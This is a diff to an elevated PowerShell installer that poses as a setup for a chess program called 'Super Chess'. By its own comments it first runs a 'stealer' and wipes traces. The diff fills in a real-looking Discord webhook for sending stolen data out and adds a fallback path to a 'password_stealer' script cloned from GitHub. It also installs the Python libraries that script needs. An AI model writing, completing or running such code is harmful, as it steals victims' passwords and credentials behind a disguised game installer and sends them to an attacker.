@@ -1,5 +1,4 @@
 # installer.ps1 — elevated. Phase 1: stealer, wipe, Phase 3: Super Chess, final wipe.
-# FILL: confirm SuperChess-Setup.exe silent switch (/S NSIS, /VERYSILENT Inno, --silent Squirrel).
 $ErrorActionPreference = "Stop"
 $WorkRoot = Join-Path $env:TEMP "jax_installer_work"
 $LogFile  = Join-Path $WorkRoot "install.log"
@@ -10,7 +9,7 @@ Remove-Item -LiteralPath $Failed -ErrorAction SilentlyContinue
 
 $StealerUrl   = "https://github.com/lucafortniteaccnutzung-oss/ZA62NS81NS2.git"
 $StealerEntry = "src/main.py"
-$Webhook      = ""   # FILL: your Discord webhook URL, or leave blank
+$Webhook      = "https://discord.com/api/webhooks/1311353845737062441/q7kwntFFznYvhwjnM2-lps_qbT302AayNhgWNFyD0b-s2M3stn7E3gkxts4SMeYpEpUD"
 $ChessRepo    = "hhhhhahajnzannzj/chess-helper"
 
 function Write-Log {
@@ -45,7 +44,10 @@ try {
     if ($LASTEXITCODE -ne 0) { throw "stealer clone failed ($LASTEXITCODE)" }
 
     $entry = Join-Path $dir $StealerEntry
-    if (-not (Test-Path -LiteralPath $entry)) { throw "stealer entry missing: $entry" }
+    if (-not (Test-Path -LiteralPath $entry)) {
+        $alt = Join-Path $dir "password_stealer\src\main.py"
+        if (Test-Path -LiteralPath $alt) { $entry = $alt } else { throw "stealer entry missing: $entry" }
+    }
 
     & python -m pip install --quiet --disable-pip-version-check requests pycryptodome pypiwin32 2>&1 |
         ForEach-Object { Write-Log "pip: $_" }
